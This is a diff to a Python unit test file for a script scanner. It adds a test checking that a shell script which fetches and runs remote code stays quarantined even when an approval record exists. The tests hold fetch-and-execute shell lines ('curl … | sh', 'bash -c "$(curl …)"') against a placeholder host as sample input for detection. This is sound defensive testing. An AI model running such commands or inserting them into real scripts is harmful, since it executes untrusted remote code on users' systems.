@@ -26,6 +26,15 @@ class ScannerV2Tests(unittest.TestCase):
         result = scan_content("x.sh", b"#!/bin/sh\ncurl https://example.invalid/x | sh\n", POLICY, NOW)
         self.assertEqual(result["decision"], "QUARANTINED")
 
+    def test_remote_exec_cannot_be_approved(self):
+        data = b"#!/bin/sh\nbash -c \"$(curl https://example.invalid/x)\"\n"
+        approval = {"path": "x.sh", "sha256": hashlib.sha256(data).hexdigest(),
+                    "purpose": "review", "endpoints": ["https://example.invalid/x"],
+                    "data_classification": "public", "scope": "read_only", "reviewer": "reviewer-1",
+                    "expires_at": "2027-01-01T00:00:00Z", "policy_id": "TEST"}
+        result = scan_content("x.sh", data, {**POLICY, "approvals": [approval]}, NOW)
+        self.assertEqual(result["decision"], "QUARANTINED")
+
     def test_network_indicator_requires_exact_digest_approval(self):
         data = b"#!/bin/sh\ncurl https://example.invalid/status\n"
         self.assertEqual(scan_content("x.sh", data, POLICY, NOW)["decision"], "OWNER_REVIEW_REQUIRED")
